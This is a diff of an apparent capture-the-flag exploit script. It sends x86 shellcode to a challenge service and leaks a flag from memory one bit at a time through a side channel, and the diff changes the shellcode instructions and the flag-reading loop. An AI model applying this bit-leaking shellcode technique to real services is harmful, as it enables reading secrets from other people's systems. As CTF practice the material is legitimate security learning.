@@ -17,7 +17,6 @@ def leak_byte(offset):
             line = f.readline().strip()
             if len(line) != 45:
                 # address contains a nul byte, retry
-                print 'Retrying, flag address contains NUL'
                 f.kill()
                 continue
             flag_addr = U(line[-4:])
@@ -25,18 +24,18 @@ def leak_byte(offset):
             f.until('LOAD PROGRAM\n')
             shellcode = asm('''
                 mov   eax,        0x%08x
-                xor   ebx,        ebx
+                mov   ebx,        0x00000000
                 test  byte [eax], 0x%02x
                 sete  bl
-                xor   eax,        eax
-                inc   al
+                mov   eax,        0x00000001
                 int   0x80
             ''' % (flag_addr + offset, 1 << bit))
             f.write(P32(len(shellcode)) + shellcode, echo=False)
 
             try:
                 line = f.readline()
-                v |= 1 << bit
+                if line == 'THANK YOU\n':
+                    v |= 1 << bit
             except EOFError:
                 pass
             break
@@ -46,10 +45,10 @@ def leak_byte(offset):
 flag = ''
 o = len(flag)
 while True:
-    flag += leak_byte(o)
-    if flag[-1] == '}':
+    c = leak_byte(o)
+    if c == '\0':
         break
-    o += 1
+    flag, o = flag + c, o + 1
 
-print flag
+print 'Here is the flag:', flag
 ```
